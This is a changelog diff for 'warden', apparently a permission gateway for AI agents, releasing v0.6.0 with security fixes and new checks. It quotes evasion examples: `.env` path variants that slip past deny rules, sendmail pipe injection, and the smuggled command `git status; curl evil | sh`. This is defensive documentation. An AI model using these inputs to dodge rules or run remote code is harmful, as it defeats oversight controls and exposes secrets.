@@ -1,6 +1,9 @@
 # Changelog
 
-## Unreleased
+## v0.6.0 (2026-11-28, alpha)
+
+Upgrading: `warden serve` now needs `--agents` (or `--no-auth` on purpose), and approvals
+pending from before are asked again (the `action_hash` is keyed now).
 
 ### Security
 - The `action_hash` is keyed (HMAC-SHA256) with a per-install secret in
@@ -12,6 +15,11 @@
   `src/../.env`, `a//b`, also with backslashes) can't be checked and denies. A deny rule
   for exactly `.env` was dodged by `./.env`.
 
+- File names a file system reads differently from their letters can't dodge a rule:
+  `.env.`, `.env::$DATA`, `.env:stream` (Windows), `.ssh/` (a final slash) and Windows
+  short names (`ENV~1`). `startswith`, `endswith` and `eq`/`in` compare the text as written
+  and as read; if the answers differ, the request is denied.
+
 - Email rules refuse MIME encoded-words (`=?utf-8?q?...?=@x.com`) and local parts
   starting with `-` or `|` (option and pipe injection in sendmail-style tools).
 
@@ -21,6 +29,17 @@
   could use up an agent's or the admin's hellos, so nobody could approve while it flooded.
 
 ### Added
+- `warden proxy` warns at start about unpinned `npx`/`uvx`/`pipx` packages, `docker run`
+  without an image digest, secret keys written in `server.env`, and a config file another
+  user could replace.
+- `warden check` warnings W022 (a command allowed by `startswith` without
+  `no_shell_syntax`), W023 (an allowed path prefix that is a whole disk or home folder) and
+  W024 (an allowed host that shows whatever is sent to it, like `webhook.site`).
+- `warden check --format json|github`: the report as JSON, or as GitHub Actions
+  annotations on the pull request.
+- Condition op `no_shell_syntax` (no value): the text uses only letters, digits, spaces
+  and `- _ . / : = , @ + %`. Next to `startswith "git "` it stops `git status; curl evil |
+  sh`, `$(...)`, redirects, globs and quotes. [Design](docs/design/no-shell-syntax.md).
 - `docs/identity-test-vectors.json`: fixed values for the identity proof, for clients in
   other languages, and `examples/typescript/warden-client.ts`, a dependency-free Node
   client that does the proof (tested in CI against a real Warden and an impostor).
